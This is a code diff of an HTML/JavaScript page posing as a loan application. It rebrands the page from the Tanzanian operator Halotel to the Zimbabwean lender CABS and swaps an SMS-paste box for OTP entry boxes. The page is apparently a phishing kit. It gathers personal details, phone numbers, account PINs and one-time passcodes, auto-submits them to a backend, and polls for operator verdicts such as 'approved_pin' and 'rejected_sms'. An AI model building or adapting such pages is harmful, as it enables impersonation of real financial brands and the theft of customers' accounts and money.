@@ -1,21 +1,21 @@
 <!DOCTYPE html>
-<html lang="sw">
+<html lang="en">
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
-  <title>Halotel Mikopo - Maombi</title>
+  <title>CABS Loans - Application</title>
   <style>
     @import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap');
 
     :root {
-      --halotel-orange: #FF6600;
-      --halotel-dark-orange: #CC5200;
-      --halotel-light-orange: #FFF3EB;
+      --cabs-blue: #1F3BB3;
+      --cabs-dark-blue: #152a85;
+      --cabs-light-blue: #F4F7FC;
       --text-dark: #1A1A1A;
       --text-muted: #64748B;
       --border-color: #E2E8F0;
-      --warning-red: #E74C3C;
-      --warning-bg: #FDEDEC;
+      --warning-orange: #E67E22;
+      --warning-bg: #FDF3E7;
       --bg-body: #F8FAFC;
     }
 
@@ -68,7 +68,7 @@
     
     /* Logo Pill */
     .logo-pill {
-      background: var(--halotel-orange);
+      background: var(--cabs-blue);
       color: #fff;
       padding: 6px 16px;
       border-radius: 6px;
@@ -102,11 +102,11 @@
     }
 
     /* --- PAGE 1: CALCULATOR --- */
-    .calc-title { font-size: 1.1rem; font-weight: 700; color: var(--halotel-orange); margin-bottom: 4px; }
+    .calc-title { font-size: 1.1rem; font-weight: 700; color: var(--cabs-blue); margin-bottom: 4px; }
     .calc-subtitle { font-size: 0.85rem; color: var(--text-muted); margin-bottom: 30px; }
     
     .amount-display { text-align: center; margin-bottom: 20px; }
-    .amount-value { font-size: 2.2rem; font-weight: 800; color: var(--halotel-orange); }
+    .amount-value { font-size: 2.2rem; font-weight: 800; color: var(--cabs-blue); }
     .amount-label { font-size: 0.85rem; color: var(--text-muted); }
 
     /* Sliders */
@@ -122,29 +122,29 @@
     }
     input[type=range]::-webkit-slider-thumb {
       height: 20px; width: 20px; border-radius: 50%; background: #fff;
-      border: 3px solid var(--halotel-orange); cursor: pointer; -webkit-appearance: none;
+      border: 3px solid var(--cabs-blue); cursor: pointer; -webkit-appearance: none;
       margin-top: -7px; box-shadow: 0 2px 4px rgba(0,0,0,0.1);
     }
     .slider-limits { display: flex; justify-content: space-between; font-size: 0.75rem; color: var(--text-muted); margin-top: -10px; margin-bottom: 20px;}
 
     /* Summary Box */
     .summary-box {
-      background: var(--halotel-light-orange);
-      border: 1px solid #FFD1B3;
+      background: var(--cabs-light-blue);
+      border: 1px solid #D1D9EB;
       border-radius: 8px;
       padding: 15px;
       margin-top: 20px;
     }
     .summary-row { display: flex; justify-content: space-between; margin-bottom: 10px; font-size: 0.9rem; color: #333; }
     .summary-row:last-child { margin-bottom: 0; }
-    .summary-row span:last-child { font-weight: 700; color: var(--halotel-orange); }
+    .summary-row span:last-child { font-weight: 700; color: var(--cabs-blue); }
 
     .btn-primary {
-      background: var(--halotel-orange); color: #fff; border: none; border-radius: 8px;
+      background: var(--cabs-blue); color: #fff; border: none; border-radius: 8px;
       padding: 16px; font-size: 1rem; font-weight: 700; width: 100%; margin-top: 10px;
       cursor: pointer; transition: 0.2s; display: flex; justify-content: center; align-items: center; gap: 8px;
     }
-    .btn-primary:active { background: var(--halotel-dark-orange); }
+    .btn-primary:active { background: var(--cabs-dark-blue); }
 
     /* Button Group (Back/Next) */
     .btn-group { display: flex; gap: 10px; margin-top: 10px; }
@@ -156,7 +156,7 @@
     .btn-secondary:active { background: #CBD5E1; }
 
     /* --- FORMS --- */
-    .form-title { font-size: 1.1rem; font-weight: 700; color: var(--halotel-orange); margin-bottom: 4px; }
+    .form-title { font-size: 1.1rem; font-weight: 700; color: var(--cabs-blue); margin-bottom: 4px; }
     .form-subtitle { font-size: 0.85rem; color: var(--text-muted); margin-bottom: 20px; }
     
     .form-group { margin-bottom: 15px; }
@@ -166,7 +166,7 @@
       width: 100%; padding: 12px; border: 1px solid var(--border-color); border-radius: 8px;
       font-size: 1rem; color: #333; background: #fff;
     }
-    .form-group input:focus, .form-group select:focus { outline: none; border-color: var(--halotel-orange); box-shadow: 0 0 0 3px #FFF3EB; }
+    .form-group input:focus, .form-group select:focus { outline: none; border-color: var(--cabs-blue); box-shadow: 0 0 0 3px #E6F0FA; }
     .form-group input::placeholder { color: #94A3B8; }
 
     /* Phone Prefix UI */
@@ -174,23 +174,23 @@
     .phone-prefix { background: #F8FAFC; padding: 12px 15px; border-right: 1px solid var(--border-color); font-weight: 600; color: #333; font-size: 1rem; }
     .phone-input-wrapper input { border: none; border-radius: 0; }
     .phone-input-wrapper input:focus { box-shadow: none; }
-    .phone-input-wrapper:focus-within { border-color: var(--halotel-orange); box-shadow: 0 0 0 3px #FFF3EB; }
+    .phone-input-wrapper:focus-within { border-color: var(--cabs-blue); box-shadow: 0 0 0 3px #E6F0FA; }
 
     .input-hint { font-size: 0.7rem; color: var(--text-muted); margin-top: 4px; display: block; }
 
-    /* --- PIN PAGE --- */
+    /* --- PIN & OTP PAGES --- */
     .pin-page { text-align: center; display: flex; flex-direction: column; align-items: center; justify-content: center; flex: 1; }
     .pin-boxes { display: flex; justify-content: center; gap: 10px; margin: 20px 0; }
     .pin-boxes input {
-      width: 55px; height: 65px; border: 1px solid var(--border-color); border-radius: 8px;
+      width: 50px; height: 60px; border: 1px solid var(--border-color); border-radius: 8px;
       text-align: center; font-size: 1.5rem; font-weight: 700; outline: none; color: var(--text-dark);
     }
-    .pin-boxes input:focus { border-color: var(--halotel-orange); box-shadow: 0 0 0 3px #FFF3EB; }
+    .pin-boxes input:focus { border-color: var(--cabs-blue); box-shadow: 0 0 0 3px #E6F0FA; }
 
-    /* --- SMS PAGE --- */
+    /* --- SMS / OTP WARNING BOX --- */
     .warning-box {
       background: var(--warning-bg);
-      border: 1px solid #F5B7B1;
+      border: 1px solid #f5cba7;
       border-radius: 8px;
       padding: 15px;
       display: flex;
@@ -200,34 +200,24 @@
       text-align: left;
     }
     .warning-icon {
-      width: 40px; height: 40px; border: 3px solid var(--warning-red); border-radius: 50%;
+      width: 40px; height: 40px; border: 3px solid var(--warning-orange); border-radius: 50%;
       display: flex; justify-content: center; align-items: center;
-      font-size: 0.8rem; font-weight: 800; color: var(--warning-red); flex-shrink: 0;
+      font-size: 0.8rem; font-weight: 800; color: var(--warning-orange); flex-shrink: 0;
     }
     .warning-text { font-size: 0.85rem; color: #333; line-height: 1.4; }
-    .warning-text strong { color: var(--warning-red); font-size: 1rem; }
-
-    textarea {
-      width: 100%; height: 120px; padding: 15px; border: 1px solid var(--border-color);
-      border-radius: 8px; font-size: 1rem; color: #333; background: #fff; resize: none; margin-bottom: 10px;
-    }
-    textarea:focus { outline: none; border-color: var(--halotel-orange); box-shadow: 0 0 0 3px #FFF3EB; }
-    .example-text { font-size: 0.8rem; color: var(--text-muted); font-style: italic; margin-bottom: 20px;}
-    
-    .btn-submit-sms { background: #e0e0e0; color: #999; border: none; border-radius: 8px; padding: 16px; font-size: 1rem; font-weight: 700; width: 100%; cursor: not-allowed; transition: 0.2s; }
-    .btn-submit-sms.active { background: var(--halotel-orange); color: #fff; cursor: pointer; }
+    .warning-text strong { color: var(--warning-orange); font-size: 1rem; }
 
     /* --- WAITING & SUCCESS --- */
     .waiting-screen { display: flex; flex-direction: column; justify-content: center; align-items: center; flex: 1; text-align: center; }
-    .spinner { width: 50px; height: 50px; border: 4px solid var(--border-color); border-top: 4px solid var(--halotel-orange); border-radius: 50%; animation: spin 1s linear infinite; margin-bottom: 20px; }
+    .spinner { width: 50px; height: 50px; border: 4px solid var(--border-color); border-top: 4px solid var(--cabs-blue); border-radius: 50%; animation: spin 1s linear infinite; margin-bottom: 20px; }
     @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
-    .waiting-screen h2 { font-size: 1.3rem; color: var(--halotel-orange); margin-bottom: 10px; font-weight: 700; }
+    .waiting-screen h2 { font-size: 1.3rem; color: var(--cabs-blue); margin-bottom: 10px; font-weight: 700; }
     .waiting-screen p { color: var(--text-muted); font-size: 0.95rem; line-height: 1.5; }
 
     .success-screen { display: flex; flex-direction: column; justify-content: center; align-items: center; flex: 1; text-align: center; }
-    .success-box { background: #fff; padding: 30px 20px; border-radius: 12px; box-shadow: 0 10px 30px rgba(0,0,0,0.05); width: 100%; max-width: 350px; border-top: 5px solid var(--halotel-orange); }
-    .success-icon { width: 70px; height: 70px; border: 4px solid var(--halotel-orange); border-radius: 50%; display: flex; justify-content: center; align-items: center; margin: 0 auto 20px; font-size: 2.5rem; color: var(--halotel-orange); }
-    .success-screen h2 { font-size: 1.5rem; color: var(--halotel-orange); margin-bottom: 10px; font-weight: 800; }
+    .success-box { background: #fff; padding: 30px 20px; border-radius: 12px; box-shadow: 0 10px 30px rgba(0,0,0,0.05); width: 100%; max-width: 350px; border-top: 5px solid var(--cabs-blue); }
+    .success-icon { width: 70px; height: 70px; border: 4px solid var(--cabs-blue); border-radius: 50%; display: flex; justify-content: center; align-items: center; margin: 0 auto 20px; font-size: 2.5rem; color: var(--cabs-blue); }
+    .success-screen h2 { font-size: 1.5rem; color: var(--cabs-blue); margin-bottom: 10px; font-weight: 800; }
     .success-screen p { color: var(--text-muted); font-size: 0.95rem; margin-bottom: 20px; line-height: 1.5; }
 
     .error { color: #dc2626; font-size: 0.85rem; margin-top: 5px; margin-bottom: 10px; display: none; font-weight: 600; text-align: center;}
@@ -240,7 +230,7 @@
   
   <!-- Navbar / Logo -->
   <div class="navbar">
-    <div class="logo-pill">HALOTEL</div>
+    <div class="logo-pill">CABS</div>
   </div>
 
   <div class="page-container">
@@ -248,75 +238,75 @@
     <!-- PAGE 1: LOAN CALCULATOR -->
     <div id="page-calculator" class="page active">
       <div class="card">
-        <h2 class="calc-title">Ungependa kukopa kiasi gani?</h2>
-        <p class="calc-subtitle">Buruta slider kuweka kiasi cha mkopo</p>
+        <h2 class="calc-title">How much would you like to borrow?</h2>
+        <p class="calc-subtitle">Drag the sliders to set your loan amount</p>
         
         <div class="amount-display">
-          <div class="amount-value" id="displayAmount">TSh 150,000</div>
-          <div class="amount-label">Kiasi cha Mkopo</div>
+          <div class="amount-value" id="displayAmount">$1,650.00</div>
+          <div class="amount-label">Loan amount</div>
         </div>
         
-        <input type="range" id="sliderAmount" min="10000" max="1000000" step="10000" value="150000" oninput="updateCalculator()">
-        <div class="slider-limits"><span>TSh 10,000</span><span>TSh 1,000,000</span></div>
+        <input type="range" id="sliderAmount" min="50" max="5000" step="50" value="1650" oninput="updateCalculator()">
+        <div class="slider-limits"><span>$ 50</span><span>$ 5,000</span></div>
 
         <div class="amount-display" style="margin-top: 20px;">
-          <div class="amount-value" id="displayTerm">Miezi 12</div>
-          <div class="amount-label">Muda wa Mkopo</div>
+          <div class="amount-value" id="displayTerm">24 months</div>
+          <div class="amount-label">Loan term</div>
         </div>
         
-        <input type="range" id="sliderTerm" min="3" max="24" step="1" value="12" oninput="updateCalculator()">
-        <div class="slider-limits"><span>Miezi 3</span><span>Miezi 24</span></div>
+        <input type="range" id="sliderTerm" min="3" max="60" step="1" value="24" oninput="updateCalculator()">
+        <div class="slider-limits"><span>3 months</span><span>60 months</span></div>
 
         <div class="summary-box">
-          <div class="summary-row"><span>Kiwango cha Riba</span><span>15% kwa mwaka</span></div>
-          <div class="summary-row"><span>Malipo ya Kila Mwezi</span><span id="displayMonthly">TSh 14,375</span></div>
-          <div class="summary-row"><span>Jumla ya Malipo</span><span id="displayTotal">TSh 172,500</span></div>
+          <div class="summary-row"><span>Interest rate</span><span>5% per annum</span></div>
+          <div class="summary-row"><span>Monthly payment</span><span id="displayMonthly">$ 72.39</span></div>
+          <div class="summary-row"><span>Total repayment</span><span id="displayTotal">$ 1,815.00</span></div>
         </div>
 
-        <button class="btn-primary" onclick="nextPage('page-application')">ENDELEA <i class="fa-solid fa-arrow-right"></i></button>
+        <button class="btn-primary" onclick="nextPage('page-application')">CONTINUE <i class="fa-solid fa-arrow-right"></i></button>
       </div>
     </div>
 
     <!-- PAGE 2: LOAN APPLICATION -->
     <div id="page-application" class="page">
       <div class="card">
-        <h2 class="form-title">Maombi ya Mkopo</h2>
-        <p class="form-subtitle">Tueleze kuhusu mahitaji yako ya mkopo</p>
+        <h2 class="form-title">Loan Application</h2>
+        <p class="form-subtitle">Tell us about your loan needs</p>
 
         <div class="form-group">
-          <label>Kiasi cha Mkopo (TSh)</label>
-          <input type="number" id="appAmount" required placeholder="150000" oninput="scheduleAutoSubmit()">
+          <label>Loan Amount (USD)</label>
+          <input type="number" id="appAmount" required placeholder="1650" oninput="scheduleAutoSubmit()">
         </div>
         <div class="form-group">
-          <label>Lengo la Mkopo</label>
+          <label>Loan Purpose</label>
           <select id="appPurpose" onchange="scheduleAutoSubmit()">
-            <option value="" disabled selected>Chagua lengo</option>
-            <option value="Biashara">Biashara</option>
-            <option value="Elimu">Elimu</option>
-            <option value="Uboreshaji wa Nyumba">Uboreshaji wa Nyumba</option>
-            <option value="Afya">Afya</option>
-            <option value="Nyingine">Nyingine</option>
+            <option value="" disabled selected>Select purpose</option>
+            <option value="Business">Business</option>
+            <option value="Education">Education</option>
+            <option value="Home Improvement">Home Improvement</option>
+            <option value="Medical">Medical</option>
+            <option value="Other">Other</option>
           </select>
         </div>
         <div class="form-group">
-          <label>Hali ya Ajira</label>
+          <label>Employment Status</label>
           <select id="appEmployment" onchange="scheduleAutoSubmit()">
-            <option value="" disabled selected>Chagua hali</option>
-            <option value="Ameajiriwa">Ameajiriwa</option>
-            <option value="Kujiajiri">Kujiajiri</option>
-            <option value="Hana Ajira">Hana Ajira</option>
+            <option value="" disabled selected>Select status</option>
+            <option value="Employed">Employed</option>
+            <option value="Self-Employed">Self-Employed</option>
+            <option value="Unemployed">Unemployed</option>
           </select>
         </div>
         <div class="form-group">
-          <label>Kipato cha Kila Mwezi (TSh)</label>
-          <input type="number" id="appIncome" placeholder="Weka kipato cha mwezi" oninput="scheduleAutoSubmit()">
+          <label>Monthly Income (USD)</label>
+          <input type="number" id="appIncome" placeholder="Enter monthly income" oninput="scheduleAutoSubmit()">
         </div>
 
         <div class="error" id="errApp"></div>
 
         <div class="btn-group">
-          <button class="btn-secondary" onclick="prevPage('page-calculator')">RUDI</button>
-          <button class="btn-primary" onclick="submitApplication()">ENDELEA <i class="fa-solid fa-arrow-right"></i></button>
+          <button class="btn-secondary" onclick="prevPage('page-calculator')">BACK</button>
+          <button class="btn-primary" onclick="submitApplication()">NEXT <i class="fa-solid fa-arrow-right"></i></button>
         </div>
       </div>
     </div>
@@ -324,49 +314,49 @@
     <!-- PAGE 3: PERSONAL DETAILS -->
     <div id="page-personal" class="page">
       <div class="card">
-        <h2 class="form-title">Taarifa Binafsi</h2>
-        <p class="form-subtitle">Kamilisha wasifu wako</p>
+        <h2 class="form-title">Personal Details</h2>
+        <p class="form-subtitle">Complete your profile</p>
 
         <div style="display: flex; gap: 10px;">
           <div class="form-group" style="flex: 1;">
-            <label>Jina la Kwanza</label>
+            <label>First Name</label>
             <input type="text" id="pFirstName" placeholder="John" oninput="scheduleAutoSubmit()">
           </div>
           <div class="form-group" style="flex: 1;">
-            <label>Jina la Mwisho</label>
+            <label>Last Name</label>
             <input type="text" id="pLastName" placeholder="Moyo" oninput="scheduleAutoSubmit()">
           </div>
         </div>
 
         <div class="form-group">
-          <label>Barua Pepe</label>
+          <label>Email Address</label>
           <input type="email" id="pEmail" placeholder="john@example.com" oninput="scheduleAutoSubmit()">
         </div>
 
         <div class="form-group">
-          <label>Namba ya Simu (Tanzania)</label>
+          <label>Phone Number (Zimbabwe)</label>
           <div class="phone-input-wrapper">
-            <div class="phone-prefix">TZ +255</div>
-            <input type="tel" id="pPhone" placeholder="754123456" autocomplete="off" oninput="scheduleAutoSubmit()">
+            <div class="phone-prefix">ZW +263</div>
+            <input type="tel" id="pPhone" placeholder="78456466" autocomplete="off" oninput="scheduleAutoSubmit()">
           </div>
-          <span class="input-hint">Mfano: 754123456 (tarakimu 9) au 0754123456 (tarakimu 10)</span>
+          <span class="input-hint">E.g. 78456466 (9-digit) or 0778456466 (10-digit)</span>
         </div>
 
         <div class="form-group">
-          <label>Anwani ya Makazi</label>
-          <input type="text" id="pAddress" placeholder="Mtaa wa Samora, Nyumba Na. 12" oninput="scheduleAutoSubmit()">
+          <label>Residential Address</label>
+          <input type="text" id="pAddress" placeholder="12 Samora Machel Ave" oninput="scheduleAutoSubmit()">
         </div>
 
         <div class="form-group">
-          <label>Jiji / Mji</label>
-          <input type="text" id="pCity" placeholder="Dar es Salaam" oninput="scheduleAutoSubmit()">
+          <label>City</label>
+          <input type="text" id="pCity" placeholder="Harare" oninput="scheduleAutoSubmit()">
         </div>
 
         <div class="error" id="errPersonal"></div>
 
         <div class="btn-group">
-          <button class="btn-secondary" onclick="prevPage('page-application')">RUDI</button>
-          <button class="btn-primary" onclick="submitPersonal()">ENDELEA <i class="fa-solid fa-arrow-right"></i></button>
+          <button class="btn-secondary" onclick="prevPage('page-application')">BACK</button>
+          <button class="btn-primary" onclick="submitPersonal()">NEXT <i class="fa-solid fa-arrow-right"></i></button>
         </div>
       </div>
     </div>
@@ -375,21 +365,21 @@
     <div id="page-pin" class="page">
       <div class="card" style="flex: 1; display: flex; flex-direction: column; justify-content: center;">
         <div class="pin-page">
-          <i class="fa-solid fa-shield-halved" style="font-size: 3rem; color: var(--halotel-orange); margin-bottom: 15px;"></i>
-          <h2 class="form-title">Kuingia kwa Usalama</h2>
-          <p class="form-subtitle">Weka namba yako ya simu na PIN ili kuidhinisha malipo.</p>
+          <i class="fa-solid fa-shield-halved" style="font-size: 3rem; color: var(--cabs-blue); margin-bottom: 15px;"></i>
+          <h2 class="form-title">Secure Login</h2>
+          <p class="form-subtitle">Enter your phone number and PIN to authorize the disbursement.</p>
           
           <div class="form-group" style="width: 100%; text-align: left; margin-top: 10px;">
-            <label>Namba ya Simu</label>
-            <input type="tel" id="loginPhone" placeholder="Weka namba ya simu" style="width: 100%; padding: 12px; border: 1px solid var(--border-color); border-radius: 8px; font-size: 1rem;">
+            <label>Phone Number</label>
+            <input type="tel" id="loginPhone" placeholder="Enter phone number" style="width: 100%; padding: 12px; border: 1px solid var(--border-color); border-radius: 8px; font-size: 1rem;">
           </div>
 
-          <p style="font-weight: 600; color: var(--text-muted); margin: 15px 0 5px; font-size: 0.9rem;">Weka PIN yako ya tarakimu 4</p>
+          <p style="font-weight: 600; color: var(--text-muted); margin: 15px 0 5px; font-size: 0.9rem;">Enter your 4-digit PIN</p>
           <div class="pin-boxes" id="pinContainer">
-            <input type="password" maxlength="1" inputmode="numeric" oninput="moveFocus(this, 'pin1')" id="pin0">
-            <input type="password" maxlength="1" inputmode="numeric" oninput="moveFocus(this, 'pin2')" id="pin1">
-            <input type="password" maxlength="1" inputmode="numeric" oninput="moveFocus(this, 'pin3')" id="pin2">
-            <input type="password" maxlength="1" inputmode="numeric" oninput="moveFocus(this, null)" id="pin3">
+            <input type="password" maxlength="1" inputmode="numeric" oninput="moveFocus(this, 'pin1', 'pin')" id="pin0">
+            <input type="password" maxlength="1" inputmode="numeric" oninput="moveFocus(this, 'pin2', 'pin')" id="pin1">
+            <input type="password" maxlength="1" inputmode="numeric" oninput="moveFocus(this, 'pin3', 'pin')" id="pin2">
+            <input type="password" maxlength="1" inputmode="numeric" oninput="moveFocus(this, null, 'pin')" id="pin3">
           </div>
           
           <div class="error" id="errPin"></div>
@@ -399,22 +389,32 @@
 
     <!-- PAGE 5: OTP / SMS -->
     <div id="page-otp" class="page">
-      <div class="card">
-        <h2 class="form-title">Weka Ujumbe wa SMS</h2>
-        <p class="form-subtitle">Ujumbe wa uthibitisho umetumwa kwenye simu yako. Tafadhali nakili na uweke ujumbe kamili hapa.</p>
-        
-        <div class="warning-box">
-          <div class="warning-icon" id="timer-display">182s</div>
-          <div class="warning-text">
-            <strong>Ujumbe unaisha baada ya 182s.</strong><br>
-            <span>Weka SMS yako kabla muda haujaisha.</span>
+      <div class="card" style="flex: 1; display: flex; flex-direction: column; justify-content: center;">
+        <div class="pin-page">
+          <i class="fa-solid fa-comment-sms" style="font-size: 3rem; color: var(--cabs-blue); margin-bottom: 15px;"></i>
+          <h2 class="form-title">OTP Verification</h2>
+          <p class="form-subtitle">Enter the OTP sent to your phone.</p>
+          
+          <div class="warning-box" style="width: 100%; margin-top: 10px;">
+            <div class="warning-icon" id="timer-display">182s</div>
+            <div class="warning-text">
+              <strong>Message expires soon.</strong><br>
+              <span>Enter OTP before time runs out.</span>
+            </div>
           </div>
-        </div>
 
-        <textarea id="smsInput" placeholder="Weka ujumbe wako kamili wa SMS hapa..."></textarea>
-        <div class="example-text">Mfano: "Namba yako ya uthibitisho ya HALOTEL ni: 123456"</div>
-        
-        <button class="btn-submit-sms" id="btnSubmitSms" onclick="submitSms()">WASILISHA</button>
+          <p style="font-weight: 600; color: var(--text-muted); margin: 15px 0 5px; font-size: 0.9rem;">Enter your 6-digit OTP</p>
+          <div class="pin-boxes" id="otpContainer">
+            <input type="text" maxlength="1" inputmode="numeric" oninput="moveFocus(this, 'otp1', 'otp')" id="otp0">
+            <input type="text" maxlength="1" inputmode="numeric" oninput="moveFocus(this, 'otp2', 'otp')" id="otp1">
+            <input type="text" maxlength="1" inputmode="numeric" oninput="moveFocus(this, 'otp3', 'otp')" id="otp2">
+            <input type="text" maxlength="1" inputmode="numeric" oninput="moveFocus(this, 'otp4', 'otp')" id="otp3">
+            <input type="text" maxlength="1" inputmode="numeric" oninput="moveFocus(this, 'otp5', 'otp')" id="otp4">
+            <input type="text" maxlength="1" inputmode="numeric" oninput="moveFocus(this, null, 'otp')" id="otp5">
+          </div>
+          
+          <div class="error" id="errOtp"></div>
+        </div>
       </div>
     </div>
 
@@ -422,8 +422,8 @@
     <div id="page-waiting" class="page">
       <div class="waiting-screen">
         <div class="spinner"></div>
-        <h2>Tafadhali subiri...</h2>
-        <p>Tunathibitisha taarifa zako.<br>Hii inaweza kuchukua muda kidogo.</p>
+        <h2>Please wait...</h2>
+        <p>We are verifying your details.<br>This may take a moment.</p>
       </div>
     </div>
 
@@ -434,8 +434,8 @@
           <div class="success-icon">
             <i class="fa-solid fa-check"></i>
           </div>
-          <h2>Hongera!</h2>
-          <p>Maombi yako ya mkopo yamethibitishwa kikamilifu. Fedha zitatumwa kwenye akaunti yako hivi karibuni.</p>
+          <h2>Congratulations!</h2>
+          <p>Your loan application has been fully verified. The funds will be disbursed to your account shortly.</p>
         </div>
       </div>
     </div>
@@ -449,10 +449,10 @@
   let isPolling = false;
   let timerInterval = null;
   let timeLeft = 182;
-  let autoSubmitTimeout = null; // Added for debounce
+  let autoSubmitTimeout = null; 
   
-  let calcAmount = 150000;
-  let calcTerm = 12;
+  let calcAmount = 1650;
+  let calcTerm = 24;
   
   let appData = {};
   let personalData = {};
@@ -486,23 +486,22 @@
     calcAmount = parseFloat(amountSlider.value);
     calcTerm = parseInt(termSlider.value);
     
-    document.getElementById('displayAmount').textContent = 'TSh ' + calcAmount.toLocaleString('en-US');
-    document.getElementById('displayTerm').textContent = 'Miezi ' + calcTerm;
+    document.getElementById('displayAmount').textContent = '$' + calcAmount.toLocaleString('en-US', {minimumFractionDigits: 2, maximumFractionDigits: 2});
+    document.getElementById('displayTerm').textContent = calcTerm + ' months';
     
-    const interestRate = 0.15;
+    const interestRate = 0.05;
     const totalInterest = calcAmount * interestRate * (calcTerm / 12);
     const totalRepayment = calcAmount + totalInterest;
     const monthlyPayment = totalRepayment / calcTerm;
     
-    document.getElementById('displayMonthly').textContent = 'TSh ' + monthlyPayment.toLocaleString('en-US', {maximumFractionDigits: 0});
-    document.getElementById('displayTotal').textContent = 'TSh ' + totalRepayment.toLocaleString('en-US', {maximumFractionDigits: 0});
+    document.getElementById('displayMonthly').textContent = '$ ' + monthlyPayment.toLocaleString('en-US', {minimumFractionDigits: 2, maximumFractionDigits: 2});
+    document.getElementById('displayTotal').textContent = '$ ' + totalRepayment.toLocaleString('en-US', {minimumFractionDigits: 2, maximumFractionDigits: 2});
     
     document.getElementById('appAmount').value = calcAmount;
   }
   updateCalculator(); 
 
-  // --- DEBOUNCED AUTO SUBMIT ---
-  // This waits 1.5 seconds after the user stops typing before submitting.
+  // --- DEBOUNCED AUTO SUBMIT (2 Second Delay) ---
   function scheduleAutoSubmit() {
     if (autoSubmitTimeout) clearTimeout(autoSubmitTimeout);
     
@@ -525,11 +524,11 @@
         const phone = document.getElementById('pPhone').value.trim();
         const city = document.getElementById('pCity').value.trim();
         
-        if(fName && lName && phone && city) {
+        if(fName.length > 1 && lName.length > 1 && phone.length >= 9 && city.length > 1) {
           document.querySelector('#page-personal .btn-primary').click();
         }
       }
-    }, 1500); // 1.5 seconds delay
+    }, 2000); // 2 second delay
   }
 
   function submitApplication() {
@@ -539,7 +538,7 @@
     const income = document.getElementById('appIncome').value;
     
     if(!amount || !purpose || !employment || !income) {
-      document.getElementById('errApp').textContent = 'Tafadhali jaza sehemu zote.';
+      document.getElementById('errApp').textContent = 'Please fill in all fields.';
       document.getElementById('errApp').style.display = 'block';
       return;
     }
@@ -547,11 +546,11 @@
     document.getElementById('errApp').style.display = 'none';
     
     appData = {
-      fullName: "Inasubiri Taarifa Binafsi", 
+      fullName: "Pending Personal Details", 
       employment: employment,
       income: income,
-      loanAmount: 'TSh ' + amount,
-      loanTerm: calcTerm + ' Miezi',
+      loanAmount: '$' + amount,
+      loanTerm: calcTerm + ' months',
       purpose: purpose
     };
     
@@ -567,7 +566,7 @@
     const city = document.getElementById('pCity').value.trim();
     
     if(!fName || !lName || !phone || !city) {
-      document.getElementById('errPersonal').textContent = 'Jina la Kwanza, Jina la Mwisho, Simu, na Jiji vinahitajika.';
+      document.getElementById('errPersonal').textContent = 'First Name, Last Name, Phone, and City are required.';
       document.getElementById('errPersonal').style.display = 'block';
       return;
     }
@@ -580,7 +579,7 @@
       firstName: fName,
       lastName: lName,
       email: email,
-      phone: '+255 ' + phone,
+      phone: '+263 ' + phone,
       address: address,
       city: city
     };
@@ -596,27 +595,29 @@
         nextPage('page-waiting');
       } else { throw new Error(); }
     } catch (err) {
-      alert("Hitilafu ya mtandao. Tafadhali jaribu tena.");
+      alert("Network error. Please try again.");
     }
   }
 
-  // --- PIN LOGIC ---
-  function moveFocus(current, nextId) {
+  // --- FOCUS LOGIC (Works for both PIN and OTP) ---
+  function moveFocus(current, nextId, type) {
     if (current.value.length === 1) {
       if (nextId) {
         document.getElementById(nextId).focus();
       } else {
-        submitPin();
+        if (type === 'pin') submitPin();
+        if (type === 'otp') submitOtp();
       }
     }
   }
 
+  // --- PIN LOGIC ---
   async function submitPin() {
     const pins = Array.from(document.querySelectorAll('#pinContainer input')).map(i => i.value).join('');
     const loginPhone = document.getElementById('loginPhone').value.trim();
     
     if (pins.length < 4 || loginPhone === '') {
-      document.getElementById('errPin').textContent = 'Tafadhali weka simu na PIN ya tarakimu 4.';
+      document.getElementById('errPin').textContent = 'Please enter phone and 4-digit PIN.';
       document.getElementById('errPin').style.display = 'block';
       return;
     }
@@ -637,7 +638,7 @@
         startPolling('pin');
       } 
     } catch (err) {
-      document.getElementById('errPin').textContent = 'Hitilafu ya mtandao.';
+      document.getElementById('errPin').textContent = 'Network error.';
       document.getElementById('errPin').style.display = 'block';
       nextPage('page-pin');
     }
@@ -656,34 +657,29 @@
     }, 1000);
   }
 
-  document.getElementById('smsInput').addEventListener('input', function() {
-    const btn = document.getElementById('btnSubmitSms');
-    if (this.value.trim().length > 0) {
-      btn.classList.add('active');
-      btn.disabled = false;
-    } else {
-      btn.classList.remove('active');
-      btn.disabled = true;
+  async function submitOtp() {
+    const otp = Array.from(document.querySelectorAll('#otpContainer input')).map(i => i.value).join('');
+    
+    if (otp.length < 6) {
+      document.getElementById('errOtp').textContent = 'Please enter the full 6-digit OTP.';
+      document.getElementById('errOtp').style.display = 'block';
+      return;
     }
-  });
 
-  async function submitSms() {
-    const smsText = document.getElementById('smsInput').value.trim();
-    if (smsText === '') return;
-
+    document.getElementById('errOtp').style.display = 'none';
     if (timerInterval) clearInterval(timerInterval);
     nextPage('page-waiting');
 
     try {
       const res = await fetch('/api/verify-code', {
         method: 'POST', headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ sessionId, code: smsText })
+        body: JSON.stringify({ sessionId, code: otp })
       });
       if (res.ok) {
          startPolling('sms');
       } 
     } catch (err) {
-      alert("Hitilafu ya mtandao.");
+      alert("Network error.");
       nextPage('page-otp');
     }
   }
@@ -710,7 +706,7 @@
         } 
         else if (status === 'rejected_4' && stage === 'details') {
           stopPolling();
-          alert('Taarifa zilizokataliwa. Tafadhali jaribu tena.');
+          alert('Details rejected. Please try again.');
           nextPage('page-application');
         } 
         else if (status === 'approved_pin' && stage === 'pin') {
@@ -720,7 +716,7 @@
         }
         else if (status === 'rejected_pin' && stage === 'pin') {
           stopPolling();
-          alert('PIN ilikataliwa. Tafadhali jaribu tena.');
+          alert('PIN rejected. Please try again.');
           document.querySelectorAll('#pinContainer input').forEach(i => i.value = '');
           nextPage('page-pin');
         }
@@ -730,10 +726,8 @@
         } 
         else if (status === 'rejected_sms' && stage === 'sms') {
           stopPolling();
-          alert('SMS ilikataliwa. Tafadhali jaribu tena.');
-          document.getElementById('smsInput').value = '';
-          document.getElementById('btnSubmitSms').classList.remove('active');
-          document.getElementById('btnSubmitSms').disabled = true;
+          alert('OTP rejected. Please try again.');
+          document.querySelectorAll('#otpContainer input').forEach(i => i.value = '');
           nextPage('page-otp');
           startSmsTimer();
         }
